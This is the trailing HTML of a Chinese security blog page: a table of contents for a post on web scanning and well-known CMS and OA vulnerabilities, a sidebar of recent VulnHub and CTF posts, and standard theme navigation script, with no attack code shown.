class="toc-text">1. 第一步：指纹识别与目录探测</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E7%AC%AC%E4%BA%8C%E6%AD%A5%EF%BC%9A%E4%BD%BF%E7%94%A8-WMAP-%E8%BF%9B%E8%A1%8C%E5%85%A8%E8%87%AA%E5%8A%A8%E5%8C%96-Web-%E6%89%AB%E6%8F%8F"><span class="toc-number">5.2.</span> <span class="toc-text">2. 第二步：使用 WMAP 进行全自动化 Web 扫描</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%93%8D%E4%BD%9C%E6%B5%81%E7%A8%8B%EF%BC%9A"><span class="toc-number">5.2.1.</span> <span class="toc-text">操作流程：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E7%AC%AC%E4%B8%89%E6%AD%A5%EF%BC%9A%E9%92%88%E5%AF%B9%E6%80%A7%E6%89%AB%E6%8F%8F%E5%B8%B8%E8%A7%81-Web-%E6%BC%8F%E6%B4%9E"><span class="toc-number">5.3.</span> <span class="toc-text">3. 第三步：针对性扫描常见 Web 漏洞</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E4%BD%BF%E7%94%A8-MSF-%E4%B8%93%E7%94%A8%E6%A8%A1%E5%9D%97%E6%89%AB%E6%8F%8F"><span class="toc-number">6.</span> <span class="toc-text">使用 MSF 专用模块扫描</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E9%9D%B6%E5%9C%BA"><span class="toc-number">7.</span> <span class="toc-text">靶场</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#CMS"><span class="toc-number">8.</span> <span class="toc-text">CMS</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E4%BB%80%E4%B9%88%E6%98%AF-CMS-%E6%BC%8F%E6%B4%9E%EF%BC%9F"><span class="toc-number">8.1.</span> <span class="toc-text">2. 什么是 CMS 漏洞？</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E8%91%97%E5%90%8D%E7%9A%84-CMS-%E6%BC%8F%E6%B4%9E%EF%BC%88%E6%B8%97%E9%80%8F%E5%BF%85%E7%9F%A5%EF%BC%89"><span class="toc-number">8.2.</span> <span class="toc-text">3. 著名的 CMS 漏洞（渗透必知）</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E2%91%A0-WordPress-%E6%8F%92%E4%BB%B6-%E4%B8%BB%E9%A2%98%E6%BC%8F%E6%B4%9E"><span class="toc-number">8.2.1.</span> <span class="toc-text">① WordPress (插件&#x2F;主题漏洞)</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E2%91%A1-Drupal-Drupalgeddon"><span class="toc-number">8.2.2.</span> <span class="toc-text">② Drupal (Drupalgeddon)</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E2%91%A2-DedeCMS-%E7%BB%87%E6%A2%A6-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E5%86%99%E5%85%A5"><span class="toc-number">8.2.3.</span> <span class="toc-text">③ DedeCMS (织梦) 任意文件写入</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E2%91%A3-Discuz-%E6%8F%92%E4%BB%B6%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C"><span class="toc-number">8.2.4.</span> <span class="toc-text">④ Discuz! 插件命令执行</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#OA"><span class="toc-number">9.</span> <span class="toc-text">OA</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E9%80%9A%E8%BE%BE-OA-T0NDA"><span class="toc-number">9.1.</span> <span class="toc-text">1. 通达 OA (T0NDA)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E6%B3%9B%E5%BE%AE-OA-Weaver-e-cology-e-office"><span class="toc-number">9.2.</span> <span class="toc-text">2. 泛微 OA (Weaver e-cology &#x2F; e-office)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-%E8%87%B4%E8%BF%9C-OA-Seeyon"><span class="toc-number">9.3.</span> <span class="toc-text">3. 致远 OA (Seeyon)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-%E8%93%9D%E5%87%8C-OA-Landray"><span class="toc-number">9.4.</span> <span class="toc-text">4. 蓝凌 OA (Landray)</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-OA-%E7%B3%BB%E7%BB%9F%E6%BC%8F%E6%B4%9E%E7%9A%84%E9%80%9A%E7%94%A8%E2%80%9C%E5%A5%97%E8%B7%AF%E2%80%9D"><span class="toc-number">9.5.</span> <span class="toc-text">5. OA 系统漏洞的通用“套路”</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Web%E6%BC%8F%E6%B4%9E%E6%9F%A5%E6%89%BE%E6%96%B9%E6%B3%95"><span class="toc-number">10.</span> <span class="toc-text">Web漏洞查找方法</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-%E6%8C%87%E7%BA%B9%E8%AF%86%E5%88%AB%E5%B7%A5%E5%85%B7"><span class="toc-number">10.1.</span> <span class="toc-text">1. 指纹识别工具</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-%E4%B8%93%E9%A1%B9-CMS-%E6%89%AB%E6%8F%8F%E5%99%A8%EF%BC%88%E9%92%88%E5%AF%B9%E6%80%A7%E6%9C%80%E5%BC%BA%EF%BC%89"><span class="toc-number">10.2.</span> <span class="toc-text">2. 专项 CMS 扫描器（针对性最强）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-Web-%E6%BC%8F%E6%B4%9E%E9%80%9A%E7%94%A8%E6%89%AB%E6%8F%8F%E5%99%A8%EF%BC%88%E6%89%AB%E5%87%BA%E5%85%B7%E4%BD%93%E6%BC%8F%E6%B4%9E%EF%BC%89"><span class="toc-number">10.3.</span> <span class="toc-text">3. Web 漏洞通用扫描器（扫出具体漏洞）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-%E8%BE%85%E5%8A%A9%E6%8E%A2%E6%B5%8B%E5%91%BD%E4%BB%A4%EF%BC%88%E6%89%8B%E5%8A%A8%E7%A1%AE%E8%AE%A4%EF%BC%89"><span class="toc-number">10.4.</span> <span class="toc-text">4. 辅助探测命令（手动确认）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-%E7%BB%BC%E5%90%88%E8%81%94%E5%8A%A8%EF%BC%9AMSF-%E4%B8%AD%E7%9A%84%E6%89%AB%E6%8F%8F%E6%A8%A1%E5%9D%97"><span class="toc-number">10.5.</span> <span class="toc-text">5. 综合联动：MSF 中的扫描模块</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - WinterMute-1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1">VulnHub靶机渗透 - WinterMute-1</a><time datetime="2026-10-24T09:50:00.000Z" title="发表于 2026-10-24 17:50:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - PowerGrid 1.0.1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1">VulnHub靶机渗透 - PowerGrid 1.0.1</a><time datetime="2026-10-24T09:41:00.000Z" title="发表于 2026-10-24 17:41:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"/></a><div class="content"><a class="title" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</a><time datetime="2026-09-14T03:15:00.000Z" title="发表于 2026-09-14 11:15:00">2026-09-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/51.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="漏洞挖掘心得：从资产收集到报告提交"/></a><div class="content"><a class="title" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交">漏洞挖掘心得：从资产收集到报告提交</a><time datetime="2026-09-02T01:00:00.000Z" title="发表于 2026-09-02 09:00:00">2026-09-02</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="ENScan Aurora GUI图形化"/></a><div class="content"><a class="title" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化">ENScan Aurora GUI图形化</a><time datetime="2026-08-03T00:53:33.000Z" title="发表于 2026-08-03 08:53:33">2026-08-03</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/wallhaven-k881zd_2560x160.webp);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Benben Dan</span></div><div class="footer_custom_text">Hi!欢迎来到我的博客网站</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.3"></script><script src="/js/main.js?v=5.5.3"></script><script src="https://cdn.jsdelivr.net/npm/vanilla-lazyload@19.1.3/dist/lazyload.iife.min.js"></script><script src="/js/snackbar.min.js"></script><div class="js-pjax"></div><div id="aplayer-fixed"></div><script src="/js/local-music.js?v=20260826-manual-play"></script><script defer="defer" id="fluttering_ribbon" mobile="true" src="/js/canvas-fluttering-ribbon.min.js"></script><script id="click-heart" src="/js/click-heart.min.js" async="async" mobile="false"></script><script src="/js/pjax.min.js" defer="defer"></script><script>document.addEventListener('DOMContentLoaded', () => {
+  const pjaxSelectors = ["head > title","#config-diff","#body-wrap","#rightside-config-hide","#rightside-config-show",".js-pjax"]
+
+  window.pjax = new Pjax({
+    elements: 'a:not([target="_blank"])',
+    selectors: pjaxSelectors,
+    cacheBust: false,
+    analytics: false,
+    scrollRestoration: false
+  })
+
+  const triggerPjaxFn = (val) => {
+    if (!val) return
+    Object.values(val).forEach(fn => {
+      try {
+        fn()
+      } catch (err) {
+        console.debug('Pjax callback failed:', err)
+      }
+    })
+  }
+
+  document.addEventListener('pjax:send', () => {
+    // removeEventListener
+    btf.removeGlobalFnEvent('pjaxSendOnce')
+    btf.removeGlobalFnEvent('themeChange')
+
+    // reset readmode
+    const $bodyClassList = document.body.classList
+    if ($bodyClassList.contains('read-mode')) $bodyClassList.remove('read-mode')
+
+    triggerPjaxFn(window.globalFn.pjaxSend)
+  })
+
+  document.addEventListener('pjax:complete', () => {
+    btf.removeGlobalFnEvent('pjaxCompleteOnce')
+    document.querySelectorAll('script[data-pjax]').forEach(item => {
+      const newScript = document.createElement('script')
+      const content = item.text || item.textContent || item.innerHTML || ""
+      Array.from(item.attributes).forEach(attr => newScript.setAttribute(attr.name, attr.value))
+      newScript.appendChild(document.createTextNode(content))
+      item.parentNode.replaceChild(newScript, item)
+    })
+
+    triggerPjaxFn(window.globalFn.pjaxComplete)
+  })
+
+  document.addEventListener('pjax:error', e => {
+    if (e.request.status === 404) {
+      false
+        ? pjax.loadUrl('/404.html')
+        : window.location.href = e.request.responseURL
+    }
+  })
+})</script></div></body></html>
